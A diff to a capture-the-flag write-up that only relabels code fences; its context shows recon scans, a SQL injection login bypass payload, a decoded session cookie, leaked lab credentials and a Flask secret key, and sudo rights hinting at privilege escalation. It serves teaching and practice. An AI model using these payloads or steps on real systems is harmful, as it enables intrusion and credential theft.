@@ -31,7 +31,7 @@ nmap -sVC -p22,8000 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey: 
 |   3072 fc:4a:e1:2e:b0:df:f2:da:ce:aa:97:d2:99:77:28:73 (RSA)
@@ -53,12 +53,12 @@ feroxbuster -u http://$TARGET:8000 -w /usr/share/seclists/Discovery/Web-Content/
 ### We see a login page, we register but nothing appears
 
 ### We try In-Band SQL injection on the login page
-```
+```text
 user:admin' or '1'='1'#
 password:123456
 ```
 **Output**
-```
+```text
 Hi smokey!!
 Welcome to the index page... 
 ```
@@ -74,7 +74,7 @@ echo "eyJpZCI6MSwibG9nZ2VkaW4iOnRydWUsInVzZXJuYW1lIjoic21va2V5In0" | base64 -d
 ```
 
 **Output**
-```
+```text
 # Payload
 j.v
 # Header
@@ -92,7 +92,7 @@ j.v
 ```
 
 **Output**
-```
+```text
  Hi smokey:My_P@ssW0rd123,niko:123456,admin:admin!!
 ```
 
@@ -112,7 +112,7 @@ sudo -l
 cat /var/opt/app/app.py
 ```
 **Output**
-```
+```python
 app.secret_key = '$uperS3cr3tK3y'
 app.config['MYSQL_HOST'] = 'localhost'
 app.config['MYSQL_USER'] = 'smokey'
@@ -138,7 +138,7 @@ sudo -l
 cat hasher.py
 ```
 **Output**
-```
+```text
 User hazel may run the following commands on ip-10-129-146-148:
     (root) SETENV: NOPASSWD: /usr/bin/python3 /home/hazel/hasher.py
 
